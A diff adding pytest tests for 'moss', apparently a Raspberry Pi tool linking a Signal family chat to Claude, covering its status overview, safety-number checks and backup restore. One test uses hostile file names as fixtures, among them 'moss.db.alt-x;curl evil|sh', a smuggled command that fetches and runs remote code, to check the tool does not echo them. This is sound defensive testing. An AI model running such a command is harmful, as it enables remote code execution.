@@ -11,12 +11,15 @@ import subprocess
 import sys
 import tempfile
 import threading
+import time
 from pathlib import Path
 
 import pytest
 from pi_bridge import GOOD_KEY
 from pi_world import PI, ROOT, Pi
-from signal_world import JONAS, MIKA, OWN, Bridge, text
+from signal_world import JONAS, MIKA, OWN, STRANGER, Bridge, text
+
+from moss import access
 
 ACCOUNT = OWN.replace("-", "")
 DIGITS = "12345 67890 " * 6
@@ -113,6 +116,90 @@ def test_the_overview_shows_no_foreign_file(pi):
     assert "letztes Zeichen:  noch keins" in good(pi.run("stand"))
 
 
+def line_of(pi, name):
+    [line] = [line for line in good(pi.run("stand")).splitlines() if line.startswith(name)]
+    return line
+
+
+def told(pi, **units):
+    (pi.folder / "units.json").write_text(json.dumps({f"moss-{name}.service": what for name, what in units.items()}))
+
+
+@pytest.mark.parametrize(
+    ("result", "words"),
+    [
+        ("exec-condition", "Thu 15:00, nichts zu tun,"),  # what systemd says after each look at a healthy bridge
+        ("success", "Thu 15:00, hat die Brücke neu gestartet, sie hatte kein Konto,"),
+        ("timeout", "Thu 15:00, FEHLER (timeout): journalctl -u moss-wache,"),
+    ],
+)
+def test_the_overview_reads_the_watch_the_right_way_round(pi, result, words):
+    told(pi, wache={"Result": result, "InactiveExitTimestamp": "Thu 15:00"})
+    assert words in line_of(pi, "wache:")
+
+
+def test_a_run_that_never_was_is_no_success(pi):
+    assert line_of(pi, "sicherung:").split(None, 1)[1] == "noch nicht gelaufen, Zeitplan active"
+
+
+@pytest.mark.parametrize(("minutes", "is_dead"), [(3, False), (19, False), (21, True), (9 * 60, True)])
+def test_an_old_sign_of_life_is_not_calm(pi, minutes, is_dead):
+    (pi.data / "leben/moss").write_text(f"{int(time.time()) - minutes * 60}\n")
+    assert ("moss arbeitet NICHT" in line_of(pi, "letztes Zeichen:")) == is_dead
+
+
+def test_the_overview_names_what_waits(pi):
+    calm = good(pi.run("stand"))
+    assert "Uhr:" not in calm
+    assert "Neustart:" not in calm
+    (pi.folder / "no-clock").touch()
+    (pi.folder / "run/reboot-required").touch()
+    assert "NICHT aus dem Netz gestellt" in line_of(pi, "Uhr:")
+    assert "FÄLLIG" in line_of(pi, "Neustart:")
+
+
+def test_the_overview_says_when_claude_cannot_be_asked(pi):
+    folder = pi.data / "chat/.config/moss"
+    (folder / "claude-release.json").touch()
+    told(pi, chat={"InvocationID": "0f"})
+    runs = "moss: Der Chat über Signal läuft. Strg-C beendet ihn.\n"
+    assert "der Schlüssel fehlt" in line_of(pi, "Claude-Freigabe:")
+    (folder / "claude.env").touch()
+    for log, words in (
+        (runs, "abgelegt, nichts beanstandet"),
+        (f"{access.NO_RELEASE}\n{runs}", "passt nicht zu dieser Version"),
+        (f"{access.NO_DOOR}\n{runs}", "Claude ist AUS"),
+        (f"{runs}moss: claude off until restart: key\n", "Claude ist AUS"),
+        ("moss: claude day ok\n", "steht nicht im Log"),  # the start is no longer in the log
+    ):
+        (pi.folder / "journal").write_text(log)
+        assert words in line_of(pi, "Claude-Freigabe:"), log
+
+
+def test_the_overview_names_only_what_moss_has_named(pi):
+    names = (
+        "moss.db.alt-20261224T000000Z ~",
+        "moss.db.alt-x;curl evil|sh",
+        "moss.db.alt-\x1b[2J",
+        "zurueckgeholt.db.neu",
+    )
+    for name in (*names, "moss.db.alt-20261224T000000Z-wal", f"moss.db.vor-{'a' * 40}", "zurueckgeholt.db.part"):
+        (pi.data / "daten" / name).touch()
+    (pi.data / "bruecke/signal-cli-alt-20261224-120000").mkdir()
+    (pi.outbox / "moss-\x1b[2JZ.db.gpg").touch()
+    said = good(pi.run("stand"))
+    lines = [line.split(None, 3)[3] for line in said.splitlines() if line.startswith("liegt noch da:")]
+    assert [line.rsplit("/", 1)[-1] for line in lines] == [
+        "moss.db.alt-20261224T000000Z-wal",
+        f"moss.db.vor-{'a' * 40}",
+        "zurueckgeholt.db.part",
+        "signal-cli-alt-20261224-120000",
+        "4 mit Namen, die moss nicht vergibt. Nichts löschen, nachfragen",
+    ]
+    assert "\x1b" not in said
+    assert "letzte Sicherung: noch keine" in said
+
+
 # ---- a step stands behind the wall of its service
 
 
@@ -123,8 +210,10 @@ def test_a_step_has_name_folders_and_environment_of_its_service(pi):
     assert "--description=moss-dienst" in call  # else systemd writes the whole command into the log
     given = {call[at + 1] for at, one in enumerate(call) if one == "-p"}
     data = pi.data
-    folders = {f"BindPaths={data}/{name}" for name in ("daten", "chat", "leben")}
-    assert given == {*folders, f"Environment=HOME={data}/chat", "MemoryMax=512M"}
+    signal = f"signal:{data}/chat/.config/moss/signal"
+    folders = {f"BindPaths={data}/{name}" for name in ("daten", "chat", "leben", signal)}
+    more = {f"InaccessiblePaths={pi.outbox}", "KillSignal=SIGINT", "TimeoutStopSec=9"}  # so Ctrl-C ends it at once
+    assert given == {*folders, *more, f"Environment=HOME={data}/chat", "MemoryMax=512M"}
 
 
 def test_every_program_of_moss_and_signal_runs_through_a_step():
@@ -178,6 +267,8 @@ def test_swapped_values_are_not_sent(pi):
 def test_the_own_identifier(pi):
     lines = [json.dumps(one) for one in (text("rote laterne 7"), text("anderes", JONAS))]
     bridge_folder(pi, inbox_jsonl="\n".join(lines))
+    assert pi.run("kennung").returncode == 1  # no word yet, but the bridge already stands: else it would take the word
+    assert ["stop", "moss-bruecke.service"] in pi.calls("systemctl")
     done = pi.run("kennung", typed="rote laterne 7\n")
     assert MIKA in good(done)
     assert JONAS not in done.stdout
@@ -221,14 +312,46 @@ def test_a_new_safety_number_is_accepted_after_comparing(pi):
     assert ["start", "--no-block", "moss-bruecke.service"] in pi.calls("systemctl")
 
 
-@pytest.mark.parametrize("typed", [DIGITS.replace("7", "8", 1), "", "12345"])
-def test_one_wrong_digit_accepts_nothing_and_leaves_the_bridge_off(pi, typed):
+def test_one_wrong_digit_accepts_nothing_and_leaves_the_bridge_off(pi):
     new_phone(pi)
-    done = pi.run("sicherheitsnummer", typed=f"ja\n\n{typed}\n")
+    done = pi.run("sicherheitsnummer", typed=f"ja\n\n{DIGITS.replace('7', '8', 1)}\n")
     assert done.returncode == 1
     assert "nichts angenommen" in done.stderr
     assert identities(pi)[MIKA][0] == "UNTRUSTED"
     assert not [call for call in pi.calls("systemctl") if call[0] == "start"]
+
+
+def test_digits_that_are_not_60_are_asked_for_again(pi):
+    new_phone(pi)
+    assert "Angenommen" in good(pi.run("sicherheitsnummer", typed=f"ja\n\n12345\n{DIGITS}\n"))
+
+
+def test_no_digits_accept_nothing(pi):
+    new_phone(pi)
+    done = pi.run("sicherheitsnummer", typed="ja\n\n\n")
+    assert (done.returncode, done.stderr.splitlines()[-1][-31:]) == (1, "Abgebrochen. Nichts angenommen.")
+    assert identities(pi)[MIKA][0] == "UNTRUSTED"
+    assert not [call for call in pi.calls("systemd-run") if "trust" in call]
+
+
+def test_a_stranger_in_the_list_does_not_block_the_parent(pi):
+    new_phone(pi)
+    known = {STRANGER: ["UNTRUSTED", "9" * 60], **identities(pi)}
+    bridge_folder(pi, identities_json=json.dumps(known))
+    done = pi.run("sicherheitsnummer", typed=f"ja\n\n{DIGITS}\n")
+    assert f"Angenommen: {MIKA}" in good(done)
+    assert "Es gibt noch andere neue Nummern" in done.stdout
+    assert identities(pi)[MIKA][0] == "TRUSTED_VERIFIED"
+    assert identities(pi)[STRANGER][0] == "UNTRUSTED"
+
+
+def test_it_says_never_to_ask_within_signal(pi):
+    new_phone(pi)
+    said = good(pi.run("sicherheitsnummer", typed=f"ja\n\n{DIGITS}\n"))
+    before, after = said.split("2. Der Elternteil schreibt")
+    assert "NIE ÜBER SIGNAL FRAGEN" in before
+    assert "das nur ihr beide wisst" in before
+    assert "NIE aus einer\n   Nachricht" in after
 
 
 def test_without_a_new_phone_nothing_is_accepted(pi):
@@ -236,6 +359,21 @@ def test_without_a_new_phone_nothing_is_accepted(pi):
     assert pi.run("sicherheitsnummer", typed="nein\n").returncode == 1
     assert identities(pi)[MIKA][0] == "UNTRUSTED"
     assert not pi.calls("systemd-run")
+    assert ["stop", "moss-bruecke.service"] in pi.calls("systemctl")
+
+
+@pytest.mark.parametrize("yes", ["Ja", "JA", "j", " ja ", "jaa\nja"])
+def test_a_yes_in_any_spelling_and_a_slip_is_asked_again(pi, yes):
+    new_phone(pi)
+    good(pi.run("sicherheitsnummer", typed=f"{yes}\n\n{DIGITS}\n"))
+
+
+def test_a_slip_does_not_turn_the_bridge_off(pi):
+    new_phone(pi)
+    done = pi.run("sicherheitsnummer", typed="jq\n")
+    assert done.returncode == 1
+    assert "Keine Antwort" in done.stderr
+    assert not [call for call in pi.calls("systemctl") if call[0] == "stop" and "befehl" not in call[1]]
 
 
 # ---- the watch over the account
@@ -309,13 +447,16 @@ def test_the_key_for_claude(pi):
 )
 def test_a_file_from_the_mac(pi, command, place):
     brought = pi.folder / "from the mac.json"
-    brought.write_text('{"kunstwort": 1}')
+    content = '{"kunstwort": 1}' if command == "claude-freigabe" else '{"installed": {"client_secret": "kunstwort"}}'
+    brought.write_text(content)
     good(pi.run(command, str(brought)))
-    assert (pi.data / place).read_text() == '{"kunstwort": 1}'
+    assert (pi.data / place).read_text() == content
     assert (pi.data / place).stat().st_mode & 0o777 == 0o600
     assert "kunstwort" not in (pi.folder / "calls.jsonl").read_text()
     assert pi.run(command, str(pi.folder / "none")).returncode == 1
-    assert (pi.data / place).read_text() == '{"kunstwort": 1}'
+    brought.write_text('{"installed": {"client_secret": 1}}' if command == "claude-freigabe" else "{}")
+    assert pi.run(command, str(brought)).returncode == 1  # the file of the other command
+    assert (pi.data / place).read_text() == content
 
 
 def test_the_calendar(pi):
@@ -365,6 +506,8 @@ def test_back_up_get_back_and_swap(pi, key):
     done = pi.run("zurueckholen", typed=private + "\n")
     assert "1 Mitglieder" in good(done)
     assert "PRIVATE" not in (pi.folder / "calls.jsonl").read_text()
+    [step] = [call for call in pi.calls("systemd-run") if "restore" in call]
+    assert not [one for one in step if "RuntimeDirectory" in one]  # /run is the same for every service
     assert private.splitlines()[5] not in done.stdout + done.stderr
     [left] = [path for path in (pi.data / "daten").iterdir() if path.name not in ("moss.db", "moss.db.lock")]
     assert left.name == "zurueckgeholt.db"
@@ -387,10 +530,40 @@ def test_a_backup_from_the_mac_on_a_new_device(pi, key):
     (pi.data / "daten").rename(pi.folder / "old device")
     (pi.data / "daten").mkdir(mode=0o700)
     good(pi.run("zurueckholen", str(brought), typed=private + "\n"))
-    assert not (pi.folder / "run/moss-holen").exists()
+    assert not list((pi.folder / "run").glob("moss-holen*"))
     assert "Eingesetzt" in good(pi.run("tauschen"))
     with sqlite3.connect(pi.data / "daten/moss.db") as conn:
         assert conn.execute("SELECT address FROM member").fetchall() == [(MIKA,)]
+
+
+def test_another_window_keeps_its_file(pi):
+    others = [pi.folder / "run" / name for name in ("moss-holen", "moss-holen.1")]
+    for other in others:
+        other.mkdir()
+    good(pi.run("stand"))
+    assert [other.exists() for other in others] == [True, True]
+
+
+def test_what_a_broken_off_attempt_left_is_named(pi):
+    (pi.outbox / "moss-20261224T023000Z.db.gpg").write_text("x")
+    left = pi.data / "daten/zurueckgeholt.db.part"
+    left.touch()
+    done = pi.run("zurueckholen", typed="irgendwas\n")
+    assert done.returncode == 1
+    assert str(left) in done.stderr  # before the key is asked for
+    assert not pi.calls("systemd-run")
+
+
+def test_a_part_of_a_lost_database_is_no_new_device(pi):
+    """A new database beside the `-wal` of the old one breaks both. A swap that was cut off: test_pi_update.py."""
+    folder = pi.data / "daten"
+    (folder / "zurueckgeholt.db").write_text("new")
+    (folder / "moss.db-wal").write_text("old")
+    done = pi.run("tauschen", typed="ja\n")
+    assert done.returncode == 1
+    assert "Nichts starten, nichts löschen" in done.stderr
+    assert not (folder / "moss.db").exists()
+    assert (folder / "zurueckgeholt.db").read_text() == "new"
 
 
 def test_a_note_that_is_no_key_brings_nothing_back(pi):
